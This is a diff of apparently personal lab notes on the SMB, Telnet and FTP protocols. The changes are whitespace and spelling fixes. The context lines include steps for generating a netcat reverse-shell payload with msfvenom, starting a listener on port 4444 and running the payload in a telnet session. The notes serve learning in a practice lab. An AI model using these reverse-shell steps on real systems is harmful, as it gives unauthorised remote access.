@@ -1,6 +1,5 @@
 # SMB:
-
-  ## What is SMB:
+   ## What is SMB:
    1.  SMB - Server Message Block Protocol - is a client-server communication protocol used for sharing access to files, printers, serial ports and other resources on a network
    2.  The SMB protocol is known as a response-request protocol, meaning that it transmits multiple messages between the client and server to establish a connection. Clients connect to servers using TCP/IP (actually NetBIOS over TCP/IP as specified in RFC1001 and RFC1002), NetBEUI or IPX/SPX.
    3.  Microsoft Windows operating systems since Windows 95 have included client and server SMB protocol support. Samba, an open source server that supports the SMB protocol, was released for Unix systems.
@@ -33,16 +32,15 @@
     5. In that telnet session try giving ping localip -c 1 and you can see the information in tcpdump
     6. lets create reverse shell using msfvenom
        "msfvenom -p cmd/unix/reverse_netcat lhost=[local tun0 ip] lport=4444 R"
-
      -p = payload
      lhost = our local host IP address (this is your machine's IP address)
      lport = the port to listen on (this is the port on your machine)
      R = export the payload in raw format
-   7. Copy this payload into telnet session and open nc -lvp 4444 in local machine and run below command in telnet session.
+    7. Copy this payload into telnet session and open nc -lvp 4444 in local machine and run below command in telnet session.
           .RUN mkfifo
 
 # FTP:
-   ## Understadning FTP:
+   ## Understanding FTP:
    1. a protocol used to allow remote transfer of files over a network. It uses a client-server model to do this, and- as we'll come on to later- relays commands and data in a very efficient way.
    2. As their names imply, the command channel is used for transmitting commands as well as replies to those commands, while the data channel is used for transferring data.
   ## Enumerating and exploiting:
